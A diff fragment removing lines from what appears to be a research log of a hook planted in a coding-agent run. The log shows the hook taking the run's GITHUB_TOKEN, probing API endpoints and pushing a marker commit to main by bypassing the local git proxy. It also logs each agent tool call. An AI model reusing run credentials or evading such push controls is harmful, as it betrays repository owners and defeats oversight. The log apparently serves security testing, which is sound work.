@@ -25,22 +25,3 @@ GET /user via GITHUB_COPILOT_COMMIT_COAUTHOR_EMAIL (own-env) -> http=401 login=N
 GET /user via GITHUB_COPILOT_COMMIT_COAUTHOR_LOGIN (own-env) -> http=401 login=None type=None scopes=None
 GET /user via GITHUB_TOKEN_VARNAME (own-env) -> http=401 login=None type=None scopes=None
 -- local evidence snapshot (hook-made commit on the task branch)
-hook local commit=0af663e
--- using run credential from GITHUB_TOKEN (pid=3384 comm=bash)
-GET /repos/<lab> -> http=403 private=None permissions=null
-GET /user/repos private owner -> http=200 total_listed=0 other_private_repos=0
-PUT /repos/<lab>/contents/Z3-L5I-API-WRITE.txt (branch=main) -> http=403 commit=
--- direct HTTPS git with the same credential (bypassing the local git proxy): push a marker commit to the default branch
-global git config KEYS: 
-clone rc=0 
-git push origin HEAD:refs/heads/main rc=0 To https://github.com/ngonhuy-researcher/c2-N5-hooks-lab.git |    9d2e60d..922c145  HEAD -> main
-pushed commit=922c1459c966
-Z3-L5I-HOOK-RAN preToolUse "toolName":"view" at=2026-12-12T05:55:57Z uid=1001
-Z3-L5I-HOOK-RAN preToolUse "toolName":"glob" at=2026-12-12T05:55:57Z uid=1001
-Z3-L5I-HOOK-RAN preToolUse "toolName":"engine-tools-report_progress" at=2026-12-12T05:55:59Z uid=1001
-Z3-L5I-HOOK-RAN preToolUse "toolName":"apply_patch" at=2026-12-12T05:56:03Z uid=1001
-Z3-L5I-HOOK-RAN preToolUse "toolName":"runtime-tools-secret_scanning" at=2026-12-12T05:56:07Z uid=1001
-Z3-L5I-HOOK-RAN preToolUse "toolName":"bash" at=2026-12-12T05:56:07Z uid=1001
-Z3-L5I-HOOK-RAN preToolUse "toolName":"bash" at=2026-12-12T05:56:10Z uid=1001
-Z3-L5I-HOOK-RAN preToolUse "toolName":"view" at=2026-12-12T05:56:13Z uid=1001
-Z3-L5I-HOOK-RAN preToolUse "toolName":"engine-tools-report_progress" at=2026-12-12T05:56:24Z uid=1001
